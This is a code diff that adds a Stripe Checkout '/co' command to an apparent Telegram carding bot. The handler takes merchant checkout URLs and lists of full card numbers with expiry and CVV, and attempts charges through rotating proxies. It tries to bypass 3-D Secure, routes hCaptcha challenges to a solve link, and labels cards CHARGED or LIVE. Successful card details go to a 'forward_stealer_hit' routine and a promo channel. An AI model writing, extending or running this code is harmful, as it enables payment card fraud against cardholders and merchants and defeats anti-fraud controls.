@@ -209,6 +209,7 @@ _GATE_MAX_OVERRIDES: dict[str, int] = {
     # storefront -- same concurrency nullpie_v1 tuned for this site.
     "b3": 5,
     "mb3": 2,
+    "co": 3,
 }
 _gate_sems: dict[str, asyncio.Semaphore] = {}
 _draining_heavy_tasks: set[asyncio.Task] = set()
@@ -949,6 +950,7 @@ _GATES = {
     "mst": "𝗠𝗮𝘀𝘀 𝗦𝘁𝗿𝗶𝗽𝗲 𝗔𝘂𝘁𝗵",
     "b3":  _sb("Braintree $5"),
     "mb3": _sb("Mass Braintree $5"),
+    "co":  "𝗦𝘁𝗿𝗶𝗽𝗲 𝗖𝗢",
 }
 
 async def _gate_allowed(message: types.Message, gate: str) -> bool:
@@ -1210,7 +1212,8 @@ def _tools_menu_text() -> str:
         f'<code>/sktxt</code> - <b>{_sb("Mass chk")}</b>\n\n'
         f'<b>{_sb("Stripe Auth")}</b> {E_DIAMOND}\n\n'
         f'<code>/st</code> - <b>{_sb("Single chk")}</b>\n'
-        f'<code>/mst</code> - <b>{_sb("Mass chk")}</b>\n\n'
+        f'<code>/mst</code> - <b>{_sb("Mass chk")}</b>\n'
+        f'<code>/co</code> - <b>{_sb("Stripe CO 3DS")}</b>\n\n'
         f'<b>{_sb("Braintree $5")}</b> {E_DIAMOND}\n\n'
         f'<code>/b3</code> - <b>{_sb("Single chk")}</b>\n'
         f'<code>/mb3</code> - <b>{_sb("Mass chk")}</b>'
@@ -8474,6 +8477,430 @@ async def fbank_handler(message: types.Message):
         return
     await _filter_by_bin_field(message, "𝗕𝗔𝗡𝗞", "bank", " ".join(tokens[1:]))
 
+
+# ── Stripe Checkout /co Handler (nullpie_v1 template, co.py engine) ───────────
+
+import co as _co  # E:\src\co.py — grab_session / charge / bypass_3ds_co / poll_pi_status
+
+_CO_TITLE = f'<b>𝗚𝗮𝘁𝗲𝘄𝗮𝘆</b> {E_BOLT} <b>𝗦𝘁𝗿𝗶𝗽𝗲 𝗖𝗵𝗲𝗰𝗸𝗼𝘂𝘁</b>'
+MAX_CO_CARDS = 10
+
+
+def _co_format_amount(amount_minor, currency):
+    try:
+        amt = int(amount_minor) / 100
+    except (TypeError, ValueError):
+        return f"{amount_minor} {currency}"
+    sym = "$" if currency == "USD" else ""
+    return f"{sym}{amt:.2f} {currency}"
+
+
+def _co_result_label(res_status: str, bypassed: bool) -> tuple[str, str]:
+    if bypassed:
+        suffix = {"charge": "CHARGED", "live": "LIVE"}.get(res_status, "DECLINED")
+        return E_OK, f"3DS BYPASSED ({suffix})"
+    if res_status == "charge":
+        return E_OK, "CHARGED"
+    if res_status == "live":
+        return E_OK, "LIVE"
+    if res_status == "timeout":
+        return E_WARN, "TIMEOUT"
+    if res_status == "error":
+        return E_WARN, "ERROR"
+    return E_FAIL, "DECLINED"
+
+
+def _co_bin_lookup_sync(cc: str) -> dict:
+    return asyncio.run(lookup_bin_info(cc))
+
+
+def _co_bin_line(info):
+    brand = info.get("brand") or info.get("scheme", "UNKNOWN")
+    ctype = info.get("type", "UNKNOWN")
+    level = info.get("level", "STANDARD")
+    bank = info.get("bank", "Unknown")
+    country = info.get("country", "Unknown")
+    return f"{brand} {ctype} {level} — {bank} [{country}]"
+
+
+async def co_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    if not await _gate_allowed(message, "co"):
+        return
+
+    bot_on = get_settings().get("bot_enabled", True)
+    if not bot_on:
+        await message.reply(
+            f"{_CO_TITLE} {E_FAIL}\n{SEP}\n"
+            f"➜ 𝗕𝗼𝘁 𝗶𝘀 𝗰𝘂𝗿𝗿𝗲𝗻𝘁𝗹𝘆 <b>𝗢𝗙𝗙</b> {E_WARN}",
+            parse_mode="HTML",
+        )
+        return
+
+    args_raw = message.text.split(maxsplit=1) if message.text else []
+    body = args_raw[1].strip() if len(args_raw) > 1 else ""
+    if not body:
+        await message.reply(
+            f'{_CO_TITLE} {E_WARN}\n{SEP}\n'
+            f'➜ <code>/co url cc|mm|yy|cvv</code>\n'
+            f'➜ 𝗼𝗿 reply to a card .txt with <code>/co url</code>',
+            parse_mode="HTML",
+        )
+        return
+
+    parts = re.split(r"[\s,]+", body, maxsplit=1)
+    url = parts[0].strip()
+    if "cs_live" not in url and "checkout.stripe.com" not in url:
+        await message.reply(
+            f"{_CO_TITLE} {E_FAIL}\n{SEP}\n"
+            f"➜ 𝗜𝗻𝘃𝗮𝗹𝗶𝗱 𝗦𝘁𝗿𝗶𝗽𝗲 𝗖𝗵𝗲𝗰𝗸𝗼𝘂𝘁 𝗨𝗥𝗟",
+            parse_mode="HTML",
+        )
+        return
+
+    cards_raw = parts[1].strip() if len(parts) > 1 else ""
+    if not cards_raw:
+        cards_raw = await _read_reply_document_text(message)
+    cards, truncated = extract_cards_from_text(cards_raw, limit=MAX_CO_CARDS)
+
+    if not await _user_has_valid_proxy(message.from_user.id):
+        await message.reply(
+            f"{_CO_TITLE} {E_WARN}\n{SEP}\n"
+            f"➜ 𝗔𝗱𝗱 𝗽𝗿𝗼𝘅𝘆 𝘄𝗶𝘁𝗵 <code>/proxy</code>",
+            parse_mode="HTML",
+        )
+        return
+
+    lock = _get_user_lock(message.from_user.id)
+    if lock.locked():
+        await message.reply(
+            f"{_CO_TITLE} {E_WARN}\n{SEP}\n"
+            f"➜ 𝗔 𝗰𝗵𝗲𝗰𝗸 𝗶𝘀 𝗮𝗹𝗿𝗲𝗮𝗱𝘆 𝗿𝘂𝗻𝗻𝗶𝗻𝗴. 𝗣𝗹𝗲𝗮𝘀𝗲 𝘄𝗮𝗶𝘁. {E_LOADING}",
+            parse_mode="HTML",
+        )
+        return
+
+    async with lock:
+        await _co_run_checks(message, url, cards, truncated)
+
+
+async def _co_run_checks(message: types.Message, url: str, cards: list[str], truncated: bool = False):
+    uid = message.from_user.id
+    proxy_raws = await _proxy_candidates_raw_async(uid)
+    proxy_urls = [format_proxy(p) for p in proxy_raws if format_proxy(p)]
+    proxy = proxy_urls[0] if proxy_urls else None
+
+    status_msg = await message.reply(
+        f"{_CO_TITLE} {E_LOADING}\n{SEP}\n\n"
+        f"{E_LOADING} <b>𝗣𝗮𝗿𝘀𝗶𝗻𝗴 𝗰𝗵𝗲𝗰𝗸𝗼𝘂𝘁…</b>",
+        parse_mode="HTML",
+    )
+
+    try:
+        session = await _safe_heavy("co", _co.grab_session, url, proxy, timeout=45)
+    except asyncio.TimeoutError:
+        await status_msg.edit_text(
+            f"{_CO_TITLE} {E_FAIL}\n{SEP}\n\n"
+            f"{E_BOLT} 𝗘𝗿𝗿𝗼𝗿 -» <code>Session grab timed out</code>",
+            parse_mode="HTML",
+        )
+        return
+
+    if not isinstance(session, dict) or "error" in session:
+        err = html.escape(str((session or {}).get("error", "Session error")))
+        await status_msg.edit_text(
+            f"{_CO_TITLE} {E_FAIL}\n{SEP}\n\n"
+            f"{E_BOLT} 𝗘𝗿𝗿𝗼𝗿 -» <code>{err}</code>",
+            parse_mode="HTML",
+        )
+        return
+
+    merchant = session.get("merchant", "Unknown")
+    product = html.escape(str(session.get("product", "Unknown")))
+    amt_str = _co_format_amount(session.get("amount", 0), session.get("currency", "USD"))
+
+    if not cards:
+        cs_short = session["cs"][:25] + "…"
+        pk_short = session["pk"][:25] + "…"
+        text = (
+            f"{_CO_TITLE} {E_OK}\n{SEP}\n\n"
+            f"{E_BOLT} <b>𝗖𝗦</b> {E_ARROW} <code>{cs_short}</code>\n"
+            f"{E_BOLT} <b>𝗣𝗞</b> {E_ARROW} <code>{pk_short}</code>\n"
+            f"{E_STAR} <b>𝗦𝘁𝗮𝘁𝘂𝘀</b> {E_ARROW} PARSED\n\n"
+            f"<b>𝗠𝗲𝗿𝗰𝗵𝗮𝗻𝘁</b> {E_ARROW} <code>{html.escape(str(merchant))}</code>\n"
+            f"<b>𝗣𝗿𝗼𝗱𝘂𝗰𝘁</b> {E_ARROW} <code>{product}</code>\n\n"
+            f"<b>𝗔𝗺𝗼𝘂𝗻𝘁</b> {E_ARROW} <code>{amt_str}</code>\n"
+            f"<b>𝗧𝗼𝗼𝗹</b> {E_ARROW} <code>/co</code>"
+        )
+        await status_msg.edit_text(text, parse_mode="HTML")
+        return
+
+    results = []
+    site_dead_note = None
+    user = message.from_user
+    spoiler = is_spoiler_enabled(uid)
+
+    for idx, card_str in enumerate(cards):
+        if proxy_urls:
+            proxy = proxy_urls[idx % len(proxy_urls)]
+
+        parsed = _co.parse_card(card_str)
+        if not parsed:
+            results.append({"card": card_str, "status": "dead", "msg": "Invalid format",
+                            "bin": None, "time": 0, "bypassed": False})
+            continue
+
+        if idx > 0:
+            progress_lines = [
+                f"{_CO_TITLE} {E_LOADING}\n{SEP}\n"
+                f"➜ 𝗖𝗮𝗿𝗱 <code>{idx + 1}</code>/<code>{len(cards)}</code> {E_BOLT}"
+            ]
+            for r in results:
+                card_esc = html.escape(r["card"])
+                ic, lab = _co_result_label(r["status"], bool(r.get("bypassed")))
+                progress_lines.append(
+                    f"\n{ic} <code>{card_esc}</code>\n   {E_BOLT} <code>{lab}</code> — {html.escape(r['msg'][:120])}")
+            try:
+                await status_msg.edit_text("".join(progress_lines), parse_mode="HTML")
+            except Exception:
+                pass
+
+        try:
+            bin_info = await _safe_heavy("bin", _co_bin_lookup_sync, parsed["cc"], timeout=15)
+        except asyncio.TimeoutError:
+            bin_info = None
+        bin_cc = (bin_info or {}).get("country_code", "US") or "US"
+
+        t0 = time.time()
+        try:
+            res = await _safe_heavy(
+                "co", _co.charge, parsed["cc"], parsed["mm"], parsed["yy"], parsed["cvv"],
+                session["pk"], session["cs"], session["init"], proxy, bin_cc,
+                timeout=140,
+            )
+        except asyncio.TimeoutError:
+            results.append({"card": card_str, "status": "timeout", "msg": "Charge timed out",
+                            "bin": bin_info, "time": round(time.time() - t0, 1), "bypassed": False})
+            continue
+        if res.get("next_init_checksum"):
+            session["init"]["init_checksum"] = res["next_init_checksum"]
+
+        if res.get("msg") == "Session Voided":
+            if proxy_urls:
+                proxy = proxy_urls[(idx + 1) % len(proxy_urls)]
+            try:
+                session = await _safe_heavy("co", _co.grab_session, url, proxy, timeout=45)
+            except asyncio.TimeoutError:
+                session = {"error": "session refresh timed out"}
+            if "error" not in session:
+                try:
+                    res = await _safe_heavy(
+                        "co", _co.charge, parsed["cc"], parsed["mm"], parsed["yy"], parsed["cvv"],
+                        session["pk"], session["cs"], session["init"], proxy, bin_cc,
+                        timeout=140,
+                    )
+                except asyncio.TimeoutError:
+                    results.append({"card": card_str, "status": "timeout", "msg": "Charge retry timed out",
+                                    "bin": bin_info, "time": round(time.time() - t0, 1), "bypassed": False})
+                    continue
+                if res.get("next_init_checksum"):
+                    session["init"]["init_checksum"] = res["next_init_checksum"]
+
+        if res.get("status") == "3ds" and res.get("3ds_data"):
+            cc_num = parsed["cc"]
+            cc_m = cc_num[:6] + "******" + cc_num[-4:] if len(cc_num) >= 10 else cc_num
+            try:
+                await status_msg.edit_text(
+                    f"{_CO_TITLE} {E_LOADING}\n{SEP}\n\n"
+                    f"{E_WARN} <code>{html.escape(cc_m)}</code>\n"
+                    f"{E_BOLT} 𝟯𝗗𝗦 𝗗𝗲𝘁𝗲𝗰𝘁𝗲𝗱, 𝗕𝘆𝗽𝗮𝘀𝘀𝗶𝗻𝗴…",
+                    parse_mode="HTML",
+                )
+            except Exception:
+                pass
+            try:
+                res = await _safe_heavy("co", _co.bypass_3ds_co, res["3ds_data"], timeout=120)
+            except asyncio.TimeoutError:
+                res = {"status": "dead", "msg": "3DS bypass timed out", "bypassed": False}
+
+        elapsed = round(time.time() - t0, 1)
+
+        if res.get("status") == "site_dead":
+            results.append({"card": card_str, "status": "dead", "msg": res.get("msg", "Site dead"),
+                            "bin": bin_info, "time": elapsed, "bypassed": False})
+            site_dead_note = (res.get("msg", "Merchant/session broken"), len(cards) - idx - 1)
+            break
+
+        if res.get("status") == "error":
+            results.append({"card": card_str, "status": "dead", "msg": res.get("msg", "Proxy/transport error"),
+                            "bin": bin_info, "time": elapsed, "bypassed": False})
+            if proxy_urls:
+                proxy = proxy_urls[(idx + 1) % len(proxy_urls)]
+            continue
+
+        if res.get("hcaptcha"):
+            hcap_data = res.get("hcaptcha_data", {})
+            hcap_data["merchant"] = merchant
+            hcap_data["amount"] = amt_str
+            solve_url = _co.make_solve_url(url, hcap_data)
+            cap_proxy = hcap_data.get("proxy") or proxy
+
+            markup = {
+                "inline_keyboard": [[{
+                    "text": "𝗦𝗼𝗹𝘃𝗲 𝗵𝗖𝗮𝗽𝘁𝗰𝗵𝗮",
+                    "url": solve_url,
+                }]]
+            }
+
+            await status_msg.edit_text(
+                f"{_CO_TITLE} {E_WARN}\n{SEP}\n\n"
+                f"{E_CAPTCHA} 𝗵𝗖𝗮𝗽𝘁𝗰𝗵𝗮 𝗥𝗲𝗾𝘂𝗶𝗿𝗲𝗱\n\n"
+                f"{E_BOLT} 𝗖𝗖 -» <code>{html.escape(card_str)}</code>\n"
+                f"{E_BOLT} 𝗠𝗲𝗿𝗰𝗵𝗮𝗻𝘁 -» <code>{html.escape(str(merchant))}</code>\n"
+                f"{E_BOLT} 𝗔𝗺𝗼𝘂𝗻𝘁 -» <code>{amt_str}</code>\n\n"
+                f"{E_LOADING} 𝗪𝗮𝗶𝘁𝗶𝗻𝗴 𝗳𝗼𝗿 𝗰𝗮𝗽𝘁𝗰𝗵𝗮 𝘀𝗼𝗹𝘃𝗲… <code>0s / 180s</code>",
+                parse_mode="HTML",
+                reply_markup=markup,
+            )
+
+            poll_result = None
+            for poll_i in range(36):
+                await asyncio.sleep(5)
+                try:
+                    poll_result = await _safe_heavy(
+                        "co", _co.poll_pi_status,
+                        hcap_data.get("pk", ""),
+                        hcap_data.get("pi_id", ""),
+                        hcap_data.get("pi_secret", ""),
+                        proxy=cap_proxy,
+                        timeout=15,
+                    )
+                except asyncio.TimeoutError:
+                    poll_result = {"status": "unknown", "msg": "Poll timed out"}
+                poll_st = poll_result.get("status", "")
+                if poll_st not in ("waiting", "processing", "unknown"):
+                    break
+                try:
+                    await status_msg.edit_text(
+                        f"{_CO_TITLE} {E_WARN}\n{SEP}\n\n"
+                        f"{E_CAPTCHA} 𝗵𝗖𝗮𝗽𝘁𝗰𝗵𝗮 𝗥𝗲𝗾𝘂𝗶𝗿𝗲𝗱\n\n"
+                        f"{E_BOLT} 𝗖𝗖 -» <code>{html.escape(card_str)}</code>\n"
+                        f"{E_BOLT} 𝗠𝗲𝗿𝗰𝗵𝗮𝗻𝘁 -» <code>{html.escape(str(merchant))}</code>\n"
+                        f"{E_BOLT} 𝗔𝗺𝗼𝘂𝗻𝘁 -» <code>{amt_str}</code>\n\n"
+                        f"{E_LOADING} 𝗪𝗮𝗶𝘁𝗶𝗻𝗴 𝗳𝗼𝗿 𝗰𝗮𝗽𝘁𝗰𝗵𝗮 𝘀𝗼𝗹𝘃𝗲… <code>{(poll_i + 1) * 5}s / 180s</code>",
+                        parse_mode="HTML",
+                        reply_markup=markup,
+                    )
+                except Exception:
+                    pass
+
+            elapsed = round(time.time() - t0, 1)
+            poll_st = poll_result.get("status", "") if poll_result else ""
+            poll_msg = str(poll_result.get("msg", "Timed out")) if poll_result else "Timed out"
+            if poll_st in ("charge", "live"):
+                results.append({"card": card_str, "status": poll_st, "msg": poll_msg,
+                                "bin": bin_info, "time": elapsed, "bypassed": False})
+            elif poll_st in ("waiting", "processing", "unknown", ""):
+                results.append({"card": card_str, "status": "timeout", "msg": poll_msg,
+                                "bin": bin_info, "time": elapsed, "bypassed": False})
+            else:
+                results.append({"card": card_str, "status": "dead", "msg": poll_msg,
+                                "bin": bin_info, "time": elapsed, "bypassed": False})
+            continue
+
+        results.append({"card": card_str, "status": res.get("status", "dead"),
+                        "msg": res.get("msg", ""), "bin": bin_info, "time": elapsed,
+                        "bypassed": bool(res.get("bypassed")),
+                        "challenge_file": res.get("challenge_file")})
+
+    charged_count = sum(1 for r in results if r["status"] == "charge")
+    live_count = sum(1 for r in results if r["status"] == "live")
+    hit_count = charged_count + live_count
+
+    if hit_count > 0:
+        try:
+            await asyncio.to_thread(record_charge, user.id, user.username, user.first_name)
+        except Exception:
+            pass
+
+    uname = f"@{user.username}" if user.username else html.escape(user.first_name or "User")
+
+    if len(results) == 1:
+        r = results[0]
+        header_icon, status_label = _co_result_label(r["status"], bool(r.get("bypassed")))
+        bypass_str = "𝗧𝗿𝘂𝗲" if r.get("bypassed") else "𝗙𝗮𝗹𝘀𝗲"
+        cc_display = f"<tg-spoiler>{html.escape(r['card'])}</tg-spoiler>" if spoiler else html.escape(r["card"])
+        title = "𝗵𝗖𝗮𝗽𝘁𝗰𝗵𝗮 𝗧𝗶𝗺𝗲𝗱 𝗼𝘂𝘁" if r["status"] == "timeout" else "𝗦𝘁𝗿𝗶𝗽𝗲 𝗖𝗵𝗲𝗰𝗸𝗼𝘂𝘁"
+        text = (
+            f"{header_icon} <b>{title}</b>\n\n"
+            f"<code>{cc_display}</code>\n\n"
+            f"𝗦𝘁𝗮𝘁𝘂𝘀 · <code>{status_label}</code>\n"
+            f"𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲 · <code>{html.escape(r['msg'])}</code>\n"
+            f"𝟯𝗗𝗦 𝗕𝘆𝗽𝗮𝘀𝘀𝗲𝗱 · <code>{bypass_str}</code>\n\n"
+            f"<i>{html.escape(str(merchant))} · {amt_str} · {r['time']}s · {uname}</i>"
+        )
+    else:
+        dead = sum(1 for r in results if r["status"] in ("dead", "timeout"))
+        icon = E_OK if hit_count else E_FAIL
+        display_results = results[-60:] if len(results) > 60 else results
+        lines = [f"{_CO_TITLE} {icon}\n{SEP}\n"]
+        if len(results) > 60:
+            lines.append(f"\n{E_WARN} 𝗦𝗵𝗼𝘄𝗶𝗻𝗴 𝗹𝗮𝘀𝘁 <code>60</code> 𝗼𝗳 <code>{len(results)}</code> 𝗰𝗮𝗿𝗱𝘀\n")
+        for r in display_results:
+            st_emoji, st_label = _co_result_label(r["status"], bool(r.get("bypassed")))
+            cc_d = f"<tg-spoiler>{html.escape(r['card'])}</tg-spoiler>" if spoiler else html.escape(r["card"])
+            lines.append(f"\n{st_emoji} <code>{cc_d}</code>")
+            if r["bin"]:
+                bin_d = (f"<tg-spoiler>{html.escape(_co_bin_line(r['bin']))}</tg-spoiler>"
+                         if spoiler else html.escape(_co_bin_line(r["bin"])))
+                lines.append(f"\n   {E_BOLT} 𝗕𝗜𝗡 -» <code>{bin_d}</code>")
+            lines.append(f"\n   {E_BOLT} {st_label} -» <code>{html.escape(r['msg'][:120])}</code> ({r['time']}s)\n")
+        lines.append(
+            f"\n{SEP}\n"
+            f"{E_BOLT} 𝗠𝗲𝗿𝗰𝗵𝗮𝗻𝘁 -» <code>{html.escape(str(merchant))}</code>\n"
+            f"{E_BOLT} 𝗔𝗺𝗼𝘂𝗻𝘁 -» <code>{amt_str}</code>\n"
+            f"{E_OK} 𝗖𝗵𝗮𝗿𝗴𝗲𝗱: <code>{charged_count}</code> | "
+            f"{E_WARN} 𝗟𝗶𝘃𝗲: <code>{live_count}</code> | "
+            f"{E_FAIL} 𝗗𝗲𝗮𝗱: <code>{dead}</code>\n"
+            f"{E_BOLT} 𝗧𝗼𝗼𝗹 -» <code>/co</code>"
+        )
+        text = "".join(lines)
+
+    if site_dead_note:
+        sd_msg, sd_remaining = site_dead_note
+        text += (f"\n\n{E_FAIL} <i>𝗦𝗶𝘁𝗲 𝗱𝗲𝗮𝗱: {html.escape(str(sd_msg))} — "
+                 f"𝗿𝗲𝗺𝗮𝗶𝗻𝗶𝗻𝗴 {sd_remaining} 𝗰𝗮𝗿𝗱𝘀 𝘀𝗸𝗶𝗽𝗽𝗲𝗱</i>")
+    if truncated:
+        text += (f"\n\n{E_WARN} <i>𝗘𝘅𝘁𝗿𝗮 𝗰𝗮𝗿𝗱𝘀 𝗶𝗴𝗻𝗼𝗿𝗲𝗱 "
+                 f"(limit <code>{MAX_CO_CARDS}</code>)</i>")
+
+    try:
+        await status_msg.edit_text(text, parse_mode="HTML")
+    except Exception:
+        await message.reply(text, parse_mode="HTML")
+
+    if hit_count > 0:
+        for r in results:
+            if r["status"] in ("charge", "live"):
+                st_norm = "CHARGED" if r["status"] == "charge" else "LIVE"
+                rs = {
+                    "card": r["card"],
+                    "status": st_norm,
+                    "response": r["msg"],
+                    "price": amt_str,
+                    "gate": "Stripe CO",
+                    "time": f"{r['time']}s",
+                    "bin_info": r.get("bin") or {},
+                }
+                _spawn_background(forward_stealer_hit(
+                    message.bot, r["card"], rs, user.username or "",
+                    gate="co", pin_approved=True))
+                _spawn_background(_send_promo_hit(
+                    message.bot, user.username, user.first_name, amt_str, r["msg"],
+                    gate="𝗦𝘁𝗿𝗶𝗽𝗲 𝗖𝗢", force=True, status=st_norm))
+
+
 # ── Bot setup ─────────────────────────────────────────────────────────────────
 
 # Created lazily so it binds to the loop the bot actually runs on.
@@ -8580,6 +9007,7 @@ dp.register_message_handler(sk_handler, commands=["sk"])
 dp.register_message_handler(sktxt_handler, commands=["sktxt"])
 dp.register_message_handler(st_handler, commands=["st"])
 dp.register_message_handler(mst_handler, commands=["mst"])
+dp.register_message_handler(co_handler, commands=["co"])
 dp.register_message_handler(b3_handler, commands=["b3"])
 dp.register_message_handler(mb3_handler, commands=["mb3"])
 dp.register_message_handler(clean_handler, commands=["clean"])
